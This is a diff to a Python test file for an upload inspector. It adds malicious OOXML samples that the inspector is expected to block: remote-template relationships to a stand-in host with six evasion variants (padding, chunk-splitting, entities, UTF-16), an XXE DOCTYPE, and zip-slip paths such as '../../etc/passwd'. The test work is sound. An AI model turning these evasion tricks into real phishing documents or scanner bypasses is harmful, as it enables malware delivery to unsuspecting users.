@@ -63,15 +63,34 @@ def test_blocks_executables_scripts_padding_macros_external_rels_ole_zipslip_and
     xlm_xlsx = _make_zip_bytes({"xl/workbook.xml": b"<wb/>", "xl/macrosheets/sheet1.xml": b"<m/>"})
     assert not inspector.inspect_bytes(xlm_xlsx, "evil.xlsx").is_safe
 
-    # External OOXML relationship (template injection)
-    ext_rel = _make_zip_bytes(
+    # External OOXML relationship (double/single quotes, whitespace, >512 KB padded, chunk-boundary >128B spaces, XML entities, UTF-16)
+    chunk_split_pad = b"<!-- " + (b"a" * 65_450) + b" -->"
+    for rels_xml in (
+        b'<Relationships><Relationship Target="https://evil.example/t.dotm" TargetMode="External"/></Relationships>',
+        b"<Relationships><Relationship Target='https://evil.example/t.dotm' TargetMode = 'External'/></Relationships>",
+        b"<Relationships><!-- " + (b"x" * 600_000) + b" --><Relationship Target='https://evil.example/t.dotm' TargetMode='External'/></Relationships>",
+        b"<Relationships>" + chunk_split_pad + b"<Relationship Target='https://evil.example/t.dotm' TargetMode" + (b" " * 200) + b"='External'/></Relationships>",
+        b'<Relationships><Relationship Target="https://evil.example/t.dotm" TargetMode="&#x45;xternal"/></Relationships>',
+        '<Relationships><Relationship Target="https://evil.example/t.dotm" TargetMode="External"/></Relationships>'.encode("utf-16"),
+    ):
+        ext_rel = _make_zip_bytes(
+            {
+                "word/document.xml": b"<w:document/>",
+                "word/_rels/settings.xml.rels": rels_xml,
+            }
+        )
+        ext_res = inspector.inspect_bytes(ext_rel, "phish.docx")
+        assert not ext_res.is_safe and ext_res.detected_type == "ooxml_external_ref_blocked"
+
+    # XXE / DOCTYPE in OOXML .rels blocked
+    xxe_rel = _make_zip_bytes(
         {
             "word/document.xml": b"<w:document/>",
-            "word/_rels/settings.xml.rels": b'<Relationship Target="https://evil.example/t.dotm" TargetMode="External"/>',
+            "word/_rels/settings.xml.rels": b'<!DOCTYPE r [<!ENTITY x "External">]><Relationships/>',
         }
     )
-    ext_res = inspector.inspect_bytes(ext_rel, "phish.docx")
-    assert not ext_res.is_safe and ext_res.detected_type == "ooxml_external_ref_blocked"
+    xxe_res = inspector.inspect_bytes(xxe_rel, "xxe.docx")
+    assert not xxe_res.is_safe and xxe_res.detected_type == "ooxml_xxe_blocked"
 
     # Zip-Slip traversal (including trailing /.. and exact ..)
     for bad_name in ("../../etc/passwd", "foo/..", ".."):
